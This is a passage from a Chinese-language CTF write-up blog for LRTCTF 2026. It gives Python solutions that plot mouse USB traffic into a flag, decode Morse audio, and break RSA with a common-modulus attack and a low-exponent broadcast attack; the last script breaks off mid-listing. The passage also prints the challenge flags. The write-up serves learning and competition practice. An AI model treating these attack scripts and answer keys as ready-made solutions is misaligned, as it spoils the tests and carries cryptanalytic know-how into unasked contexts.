class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> matplotlib.pyplot <span class="keyword">as</span> plt</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">signed8</span>(<span class="params">b</span>):</span><br><span class="line">    <span class="keyword">return</span> b - <span class="number">256</span> <span class="keyword">if</span> b &gt; <span class="number">127</span> <span class="keyword">else</span> b</span><br><span class="line"></span><br><span class="line">xs, ys = [], []</span><br><span class="line">x = y = <span class="number">0</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">with</span> <span class="built_in">open</span>(<span class="string">&quot;C:/Users/Lenovo/Desktop/mouse.txt&quot;</span>, <span class="string">&quot;r&quot;</span>, encoding=<span class="string">&quot;utf-16&quot;</span>) <span class="keyword">as</span> f:</span><br><span class="line">    <span class="keyword">for</span> line <span class="keyword">in</span> f:</span><br><span class="line">        line = line.strip()</span><br><span class="line">        <span class="keyword">if</span> <span class="built_in">len</span>(line) != <span class="number">8</span>:</span><br><span class="line">            <span class="keyword">continue</span></span><br><span class="line">        </span><br><span class="line">        <span class="comment"># 提取字节</span></span><br><span class="line">        btn = <span class="built_in">int</span>(line[<span class="number">0</span>:<span class="number">2</span>], <span class="number">16</span>)</span><br><span class="line">        dx  = signed8(<span class="built_in">int</span>(line[<span class="number">2</span>:<span class="number">4</span>], <span class="number">16</span>))</span><br><span class="line">        dy  = signed8(<span class="built_in">int</span>(line[<span class="number">4</span>:<span class="number">6</span>], <span class="number">16</span>))</span><br><span class="line"></span><br><span class="line">        <span class="comment"># 核心：过滤掉不合理的大跳变，但稍微放宽一点阈值到 30</span></span><br><span class="line">        <span class="keyword">if</span> <span class="built_in">abs</span>(dx) &gt; <span class="number">30</span> <span class="keyword">or</span> <span class="built_in">abs</span>(dy) &gt; <span class="number">30</span>:</span><br><span class="line">            <span class="keyword">continue</span></span><br><span class="line"></span><br><span class="line">        <span class="comment"># 累加坐标</span></span><br><span class="line">        x += dx</span><br><span class="line">        y += dy</span><br><span class="line"></span><br><span class="line">        <span class="comment"># 只要鼠标移动了，就记录</span></span><br><span class="line">        <span class="keyword">if</span> dx != <span class="number">0</span> <span class="keyword">or</span> dy != <span class="number">0</span>:</span><br><span class="line">            xs.append(x)</span><br><span class="line">            ys.append(y)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 画散点图，点调小一点</span></span><br><span class="line">plt.figure(figsize=(<span class="number">12</span>, <span class="number">8</span>))</span><br><span class="line">plt.scatter(xs, ys, s=<span class="number">2</span>, c=<span class="string">&#x27;black&#x27;</span>, marker=<span class="string">&#x27;.&#x27;</span>) <span class="comment"># s是点的大小</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 屏幕 Y 轴反转</span></span><br><span class="line">plt.gca().invert_yaxis()</span><br><span class="line">plt.axis(<span class="string">&#x27;equal&#x27;</span>)</span><br><span class="line">plt.axis(<span class="string">&#x27;off&#x27;</span>)</span><br><span class="line">plt.tight_layout()</span><br><span class="line">plt.savefig(<span class="string">&quot;trajectory_scatter.png&quot;</span>, dpi=<span class="number">300</span>)</span><br><span class="line">plt.show()</span><br><span class="line"></span><br><span class="line"><span class="built_in">print</span>(<span class="string">f&quot;共记录 <span class="subst">&#123;<span class="built_in">len</span>(xs)&#125;</span> 个坐标点&quot;</span>)</span><br></pre></td></tr></table></figure></div>
+
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> matplotlib.pyplot <span class="keyword">as</span> plt</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">signed8</span>(<span class="params">b</span>):</span><br><span class="line">    <span class="keyword">return</span> b - <span class="number">256</span> <span class="keyword">if</span> b &gt; <span class="number">127</span> <span class="keyword">else</span> b</span><br><span class="line"></span><br><span class="line">xs, ys = [], []</span><br><span class="line">x = y = <span class="number">0</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">with</span> <span class="built_in">open</span>(<span class="string">&quot;C:/Users/Lenovo/Desktop/mouse.txt&quot;</span>, <span class="string">&quot;r&quot;</span>, encoding=<span class="string">&quot;utf-16&quot;</span>) <span class="keyword">as</span> f:</span><br><span class="line">    <span class="keyword">for</span> line <span class="keyword">in</span> f:</span><br><span class="line">        line = line.strip()</span><br><span class="line">        <span class="keyword">if</span> <span class="built_in">len</span>(line) != <span class="number">8</span>:</span><br><span class="line">            <span class="keyword">continue</span></span><br><span class="line">        </span><br><span class="line">        btn = <span class="built_in">int</span>(line[<span class="number">0</span>:<span class="number">2</span>], <span class="number">16</span>)</span><br><span class="line">        dx  = signed8(<span class="built_in">int</span>(line[<span class="number">2</span>:<span class="number">4</span>], <span class="number">16</span>))</span><br><span class="line">        dy  = signed8(<span class="built_in">int</span>(line[<span class="number">4</span>:<span class="number">6</span>], <span class="number">16</span>))</span><br><span class="line"></span><br><span class="line">        <span class="comment"># 过滤掉异常的飞线</span></span><br><span class="line">        <span class="keyword">if</span> <span class="built_in">abs</span>(dx) &gt; <span class="number">30</span> <span class="keyword">or</span> <span class="built_in">abs</span>(dy) &gt; <span class="number">30</span>:</span><br><span class="line">            <span class="keyword">continue</span></span><br><span class="line"></span><br><span class="line">        <span class="comment"># 核心修改：如果是左键按下，才记录轨迹</span></span><br><span class="line">        <span class="comment"># 如果鼠标没按下只是移动，就不记录，直接跳过</span></span><br><span class="line">        <span class="keyword">if</span> (btn &amp; <span class="number">0x01</span>) == <span class="number">0</span>:</span><br><span class="line">            <span class="keyword">continue</span></span><br><span class="line"></span><br><span class="line">        x += dx</span><br><span class="line">        y += dy</span><br><span class="line">        xs.append(x)</span><br><span class="line">        ys.append(y)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 画图</span></span><br><span class="line">plt.figure(figsize=(<span class="number">12</span>, <span class="number">6</span>)) <span class="comment"># 比例尽量宽一点，适合放文字</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 直接一笔连成线，线粗一点</span></span><br><span class="line">plt.plot(xs, ys, linewidth=<span class="number">2</span>, color=<span class="string">&#x27;black&#x27;</span>)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 屏幕坐标 Y 轴反转</span></span><br><span class="line">plt.gca().invert_yaxis()</span><br><span class="line"></span><br><span class="line"><span class="comment"># 去掉坐标轴和边框，只留中间的图案</span></span><br><span class="line">plt.axis(<span class="string">&#x27;off&#x27;</span>)</span><br><span class="line">plt.axis(<span class="string">&#x27;equal&#x27;</span>) </span><br><span class="line">plt.tight_layout()</span><br><span class="line"></span><br><span class="line"><span class="comment"># 保存并显示</span></span><br><span class="line">plt.savefig(<span class="string">&quot;flag_final.png&quot;</span>, dpi=<span class="number">300</span>, bbox_inches=<span class="string">&#x27;tight&#x27;</span>)</span><br><span class="line">plt.show()</span><br></pre></td></tr></table></figure></div>
+
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> matplotlib.pyplot <span class="keyword">as</span> plt</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">signed8</span>(<span class="params">b</span>):</span><br><span class="line">    <span class="keyword">return</span> b - <span class="number">256</span> <span class="keyword">if</span> b &gt; <span class="number">127</span> <span class="keyword">else</span> b</span><br><span class="line"></span><br><span class="line"><span class="comment"># 收集所有点</span></span><br><span class="line">pts_x = []</span><br><span class="line">pts_y = []</span><br><span class="line">x = y = <span class="number">0</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">with</span> <span class="built_in">open</span>(<span class="string">&quot;C:/Users/Lenovo/Desktop/mouse.txt&quot;</span>, <span class="string">&quot;r&quot;</span>, encoding=<span class="string">&quot;utf-16&quot;</span>) <span class="keyword">as</span> f:</span><br><span class="line">    <span class="keyword">for</span> line <span class="keyword">in</span> f:</span><br><span class="line">        line = line.strip()</span><br><span class="line">        <span class="keyword">if</span> <span class="built_in">len</span>(line) != <span class="number">8</span>:</span><br><span class="line">            <span class="keyword">continue</span></span><br><span class="line">        </span><br><span class="line">        btn = <span class="built_in">int</span>(line[<span class="number">0</span>:<span class="number">2</span>], <span class="number">16</span>)</span><br><span class="line">        dx  = signed8(<span class="built_in">int</span>(line[<span class="number">2</span>:<span class="number">4</span>], <span class="number">16</span>))</span><br><span class="line">        dy  = signed8(<span class="built_in">int</span>(line[<span class="number">4</span>:<span class="number">6</span>], <span class="number">16</span>))</span><br><span class="line"></span><br><span class="line">        <span class="comment"># 只要有移动就记录累加坐标（不要过度过滤，保留微小移动）</span></span><br><span class="line">        x += dx</span><br><span class="line">        y += dy</span><br><span class="line"></span><br><span class="line">        <span class="comment"># 收集所有坐标点</span></span><br><span class="line">        pts_x.append(x)</span><br><span class="line">        pts_y.append(y)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 画图设置</span></span><br><span class="line">plt.figure(figsize=(<span class="number">12</span>, <span class="number">8</span>))</span><br><span class="line"></span><br><span class="line"><span class="comment"># 核心：使用散点图 (scatter)，将点画成小方块</span></span><br><span class="line"><span class="comment"># s=5 是点的大小，c=&#x27;black&#x27; 是黑色，marker=&#x27;s&#x27; 代表 square 正方形（更接近像素点）</span></span><br><span class="line">plt.scatter(pts_x, pts_y, s=<span class="number">5</span>, c=<span class="string">&#x27;black&#x27;</span>, marker=<span class="string">&#x27;s&#x27;</span>)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 翻转 Y 轴（屏幕坐标Y向下为正）</span></span><br><span class="line">plt.gca().invert_yaxis()</span><br><span class="line"></span><br><span class="line"><span class="comment"># 去掉坐标轴，保持比例</span></span><br><span class="line">plt.axis(<span class="string">&#x27;equal&#x27;</span>)</span><br><span class="line">plt.axis(<span class="string">&#x27;off&#x27;</span>)</span><br><span class="line"></span><br><span class="line">plt.tight_layout()</span><br><span class="line">plt.savefig(<span class="string">&quot;flag_dots.png&quot;</span>, dpi=<span class="number">300</span>, bbox_inches=<span class="string">&#x27;tight&#x27;</span>)</span><br><span class="line">plt.show()</span><br></pre></td></tr></table></figure></div>
+
+<p><img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="https://kivvs.github.io/images/LRTCTF2026%E9%83%A8%E5%88%86WP-11.png"
+                     
+                ></p>
+<h3 id="FLAG-1"><a href="#FLAG-1" class="headerlink" title="FLAG"></a>FLAG</h3><p><code>**lrtctf{f08540829e577d6517b4ecf80de8e79a}**</code></p>
+<h2 id="听音"><a href="#听音" class="headerlink" title="听音"></a>听音</h2><h3 id="操作内容-2"><a href="#操作内容-2" class="headerlink" title="操作内容"></a>操作内容</h3><p><img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="https://kivvs.github.io/images/LRTCTF2026%E9%83%A8%E5%88%86WP-12.png"
+                     
+                ></p>
+<p>明显的摩斯密码，听出编码后直接解密即可</p>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">-----  ....-  ....-  ..---  -----  ..-.  .  .  -..  .----  .....  ---..  .....</span><br><span class="line">.  .----  .-  .....  -....  ---..  ---..  -.-.  ....-  ---..  -....  --...</span><br><span class="line">-.-.  .  .----  -----  ...--  -.-.  ...--</span><br></pre></td></tr></table></figure></div>
+
+<p>解得04420FEED1585E1A5688C4867CE103C3</p>
+<h3 id="FLAG-2"><a href="#FLAG-2" class="headerlink" title="FLAG"></a>FLAG</h3><p>flag 为 <code>lrtctf{04420FEED1585E1A5688C4867CE103C3}</code></p>
+<h2 id="签到题"><a href="#签到题" class="headerlink" title="签到题"></a>签到题</h2><h3 id="操作内容-3"><a href="#操作内容-3" class="headerlink" title="操作内容"></a>操作内容</h3><p><img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="https://kivvs.github.io/images/LRTCTF2026%E9%83%A8%E5%88%86WP-13.png"
+                     
+                ></p>
+<h3 id="FLAG-3"><a href="#FLAG-3" class="headerlink" title="FLAG"></a>FLAG</h3><p><code>**lrtctf{W31c0m3_70_lrtctf2026_final_h4v3_phun!}**</code></p>
+<h2 id="问卷"><a href="#问卷" class="headerlink" title="问卷"></a>问卷</h2><h3 id="操作内容-4"><a href="#操作内容-4" class="headerlink" title="操作内容"></a>操作内容</h3><p>无</p>
+<h3 id="FLAG-4"><a href="#FLAG-4" class="headerlink" title="FLAG"></a>FLAG</h3><p><strong>lrtctf{lrtctf_1s_s0_3asy!}</strong></p>
+<h2 id="ez-23"><a href="#ez-23" class="headerlink" title="ez_23@"></a>ez_23@</h2><h3 id="操作内容-5"><a href="#操作内容-5" class="headerlink" title="操作内容"></a>操作内容</h3><div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">n = <span class="number">98431514160887347271189769602169191951513258485773947455606372502958270253217575729450758538759746913329549019298102926080143126585286702387524230478879382793217326618989030707925842715078486852366475683112165008249549264898926383259641085248861867606940137730183444091542668451702335703716374378819558470583</span> </span><br><span class="line">e1 = <span class="number">65537</span> </span><br><span class="line">c1 = <span class="number">41430169705919591464045305283843887516857601814606429122868169321811710472235615660605172933859621784859162136537003799698836903164282904050692156423576548846402849159339992767083708701214116277226265698503031091222874007004290688235596976071157295913782023974901717644923547515310749635943256341245695418912</span> </span><br><span class="line">e2 = <span class="number">17</span> </span><br><span class="line">c2 = <span class="number">67710393944851194619933845787696198747640939480699751252185025856408860932160625815279872238417746390747470516817475115718413448993398698630461649870348008482767224423425492502977024555769667205141448269181966828389809652633381132581953741165322840449578244785502008163883930298743514028283939687565893796953</span></span><br></pre></td></tr></table></figure></div>
+
+<p>这里是很明显的 RSA 共模攻击，我们需要用Bezout 系数求 a,b 值，使 a<em>e1 + b</em>e2 &#x3D; 1，再定义一个<code>mod_pow_signed</code>解出 m ，再将其转换为字符串</p>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">解 65537a + 17b = <span class="number">1</span></span><br><span class="line"><span class="number">65537</span> = <span class="number">17</span>*<span class="number">3855</span> + <span class="number">2</span></span><br><span class="line"><span class="number">17</span> = <span class="number">2</span>*<span class="number">8</span> + <span class="number">1</span></span><br><span class="line"><span class="number">2</span> = <span class="number">1</span>*<span class="number">2</span> + <span class="number">0</span></span><br><span class="line">最终经过多次验证得到a = -<span class="number">8</span>, b = <span class="number">30841</span></span><br></pre></td></tr></table></figure></div>
+
+<p>最开始我是写了两个小脚本的，后面让网页版 deepseak 帮我整合了一下</p>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line">n = <span class="number">98431514160887347271189769602169191951513258485773947455606372502958270253217575729450758538759746913329549019298102926080143126585286702387524230478879382793217326618989030707925842715078486852366475683112165008249549264898926383259641085248861867606940137730183444091542668451702335703716374378819558470583</span></span><br><span class="line">e1 = <span class="number">65537</span></span><br><span class="line">c1 = <span class="number">41430169705919591464045305283843887516857601814606429122868169321811710472235615660605172933859621784859162136537003799698836903164282904050692156423576548846402849159339992767083708701214116277226265698503031091222874007004290688235596976071157295913782023974901717644923547515310749635943256341245695418912</span></span><br><span class="line">e2 = <span class="number">17</span></span><br><span class="line">c2 = <span class="number">67710393944851194619933845787696198747640939480699751252185025856408860932160625815279872238417746390747470516817475115718413448993398698630461649870348008482767224423425492502977024555769667205141448269181966828389809652633381132581953741165322840449578244785502008163883930298743514028283939687565893796953</span></span><br><span class="line"></span><br><span class="line">a = -<span class="number">8</span></span><br><span class="line">b = <span class="number">30841</span></span><br><span class="line"></span><br><span class="line">part1 = <span class="built_in">pow</span>(c1, a, n)  <span class="comment"># 自动处理负指数</span></span><br><span class="line">part2 = <span class="built_in">pow</span>(c2, b, n)</span><br><span class="line">m = (part1 * part2) % n</span><br><span class="line"><span class="built_in">print</span>(m)</span><br></pre></td></tr></table></figure></div>
+
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">m = <span class="number">2923727720752169966013027461797392737096893250456494248340284606999421</span></span><br><span class="line">b = m.to_bytes((m.bit_length()+<span class="number">7</span>)//<span class="number">8</span>, <span class="string">&#x27;big&#x27;</span>)</span><br><span class="line"><span class="built_in">print</span>(b)</span><br></pre></td></tr></table></figure></div>
+
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">#!/usr/bin/env python3</span></span><br><span class="line"><span class="comment"># -*- coding: utf-8 -*-</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">from</span> Crypto.Util.number <span class="keyword">import</span> long_to_bytes, inverse</span><br><span class="line"><span class="keyword">from</span> math <span class="keyword">import</span> gcd</span><br><span class="line"></span><br><span class="line"><span class="comment"># ========== 题目参数 ==========</span></span><br><span class="line">n = <span class="number">98431514160887347271189769602169191951513258485773947455606372502958270253217575729450758538759746913329549019298102926080143126585286702387524230478879382793217326618989030707925842715078486852366475683112165008249549264898926383259641085248861867606940137730183444091542668451702335703716374378819558470583</span></span><br><span class="line">e1 = <span class="number">65537</span></span><br><span class="line">c1 = <span class="number">41430169705919591464045305283843887516857601814606429122868169321811710472235615660605172933859621784859162136537003799698836903164282904050692156423576548846402849159339992767083708701214116277226265698503031091222874007004290688235596976071157295913782023974901717644923547515310749635943256341245695418912</span></span><br><span class="line">e2 = <span class="number">17</span></span><br><span class="line">c2 = <span class="number">67710393944851194619933845787696198747640939480699751252185025856408860932160625815279872238417746390747470516817475115718413448993398698630461649870348008482767224423425492502977024555769667205141448269181966828389809652633381132581953741165322840449578244785502008163883930298743514028283939687565893796953</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># ========== 步骤 1：验证 gcd(e1, e2) == 1 ==========</span></span><br><span class="line">g = gcd(e1, e2)</span><br><span class="line"><span class="built_in">print</span>(<span class="string">f&quot;[*] gcd(e1, e2) = <span class="subst">&#123;g&#125;</span>&quot;</span>)</span><br><span class="line"><span class="keyword">assert</span> g == <span class="number">1</span>, <span class="string">&quot;e1 和 e2 不互素，无法直接共模攻击&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># ========== 步骤 2：扩展欧几里得求 a, b 使 a*e1 + b*e2 = 1 ==========</span></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">egcd</span>(<span class="params">a, b</span>):</span><br><span class="line">    <span class="keyword">if</span> b == <span class="number">0</span>:</span><br><span class="line">        <span class="keyword">return</span> (a, <span class="number">1</span>, <span class="number">0</span>)</span><br><span class="line">    g, x1, y1 = egcd(b, a % b)</span><br><span class="line">    x = y1</span><br><span class="line">    y = x1 - (a // b) * y1</span><br><span class="line">    <span class="keyword">return</span> (g, x, y)</span><br><span class="line"></span><br><span class="line">g2, a, b = egcd(e1, e2)</span><br><span class="line"><span class="built_in">print</span>(<span class="string">f&quot;[*] Bezout 系数: a = <span class="subst">&#123;a&#125;</span>, b = <span class="subst">&#123;b&#125;</span>&quot;</span>)</span><br><span class="line"><span class="built_in">print</span>(<span class="string">f&quot;[*] 验证: a*e1 + b*e2 = <span class="subst">&#123;a*e1 + b*e2&#125;</span>&quot;</span>)</span><br><span class="line"><span class="keyword">assert</span> a * e1 + b * e2 == <span class="number">1</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># ========== 步骤 3：计算 m = c1^a * c2^b mod n ==========</span></span><br><span class="line"><span class="comment"># 如果指数为负，则用模逆</span></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">mod_pow_signed</span>(<span class="params">base, exp, mod</span>):</span><br><span class="line">    <span class="keyword">if</span> exp &lt; <span class="number">0</span>:</span><br><span class="line">        base = inverse(base, mod)</span><br><span class="line">        exp = -exp</span><br><span class="line">    <span class="keyword">return</span> <span class="built_in">pow</span>(base, exp, mod)</span><br><span class="line"></span><br><span class="line">m1 = mod_pow_signed(c1, a, n)</span><br><span class="line">m2 = mod_pow_signed(c2, b, n)</span><br><span class="line">m = (m1 * m2) % n</span><br><span class="line"></span><br><span class="line"><span class="built_in">print</span>(<span class="string">f&quot;[*] 明文整数 m = <span class="subst">&#123;m&#125;</span>&quot;</span>)</span><br><span class="line"></span><br><span class="line"><span class="comment"># ========== 步骤 4：转成字节，得到 flag ==========</span></span><br><span class="line">flag_bytes = long_to_bytes(m)</span><br><span class="line"><span class="built_in">print</span>(<span class="string">f&quot;[*] 明文字节 = <span class="subst">&#123;flag_bytes&#125;</span>&quot;</span>)</span><br><span class="line"></span><br><span class="line"><span class="keyword">try</span>:</span><br><span class="line">    flag = flag_bytes.decode(<span class="string">&#x27;utf-8&#x27;</span>)</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">f&quot;[+] Flag: <span class="subst">&#123;flag&#125;</span>&quot;</span>)</span><br><span class="line"><span class="keyword">except</span> UnicodeDecodeError:</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;[-] 解码失败，可能 m 不是直接编码的 flag，尝试其他编码方式&quot;</span>)</span><br><span class="line">    <span class="comment"># 如果明文不是直接 utf-8 编码的 flag，可能是 PKCS 填充，这里一般直接成功</span></span><br></pre></td></tr></table></figure></div>
+
+<p><img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="https://kivvs.github.io/images/LRTCTF2026%E9%83%A8%E5%88%86WP-14.png"
+                     
+                ></p>
+<h3 id="FLAG-5"><a href="#FLAG-5" class="headerlink" title="FLAG"></a>FLAG</h3><p><code>**lrtctf{common_modulus_attack}**</code></p>
+<h2 id="Silent-Broadcast-crypto"><a href="#Silent-Broadcast-crypto" class="headerlink" title="Silent Broadcast(crypto)"></a>Silent Broadcast(crypto)</h2><h3 id="操作内容-6"><a href="#操作内容-6" class="headerlink" title="操作内容"></a>操作内容</h3><p>三个数据包 <code>alpha</code>、<code>beta</code>、<code>gamma</code>满足明文相同、指数相同、模数不同，很容易就能联想到低指数广播攻击，代码中已经写好了三个关键函数只要写脚本把他们串起来就好了</p>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br><span class="line">87</span><br><span class="line">88</span><br><span class="line">89</span><br><span class="line">90</span><br><span class="line">91</span><br><span class="line">92</span><br><span class="line">93</span><br><span class="line">94</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">from</span> math <span class="keyword">import</span> prod</span><br><span class="line"></span><br><span class="line">E = <span class="number">3</span></span><br><span class="line"></span><br><span class="line">packets = [</span><br><span class="line">    &#123;</span><br><span class="line">        <span class="string">&quot;device&quot;</span>: <span class="string">&quot;alpha&quot;</span>,</span><br><span class="line">        <span class="string">&quot;n&quot;</span>: <span class="number">132111391938796015570812962000815176036068052550015619469461774748462641838517346829223389138817488892265747381516037804124109000900237907388616246780184457359908360923361016722766184086860223326016142662595794479062149535813606266669148880814255794078179508459984840573970218059426339580293854062693677541203</span>,</span><br><span class="line">        <span class="string">&quot;e&quot;</span>: <span class="number">3</span>,</span><br><span class="line">        <span class="string">&quot;data&quot;</span>: <span class="number">9350827553280369628999104613936543175021426316980818077380453958584157521232324535369375619309650706161140582027515355043918852859658183851700228786032381689299259492007433363885744515854352473790843021724546169393057929638034654349796709198318275394342253669</span></span><br><span class="line">    &#125;,</span><br><span class="line"></span><br><span class="line">    &#123;</span><br><span class="line">        <span class="string">&quot;device&quot;</span>: <span class="string">&quot;beta&quot;</span>,</span><br><span class="line">        <span class="string">&quot;n&quot;</span>: <span class="number">99981430014524046636458912593227067654071380584027407749230698392622548159114098740020292250656174033121841918075717550559388531417551115958117102938443226694309913420308986699489845421223823843442434637485400768691583103965617893711206472036380199907754818296853069508694621802558441969912703165753873657507</span>,</span><br><span class="line">        <span class="string">&quot;e&quot;</span>: <span class="number">3</span>,</span><br><span class="line">        <span class="string">&quot;data&quot;</span>: <span 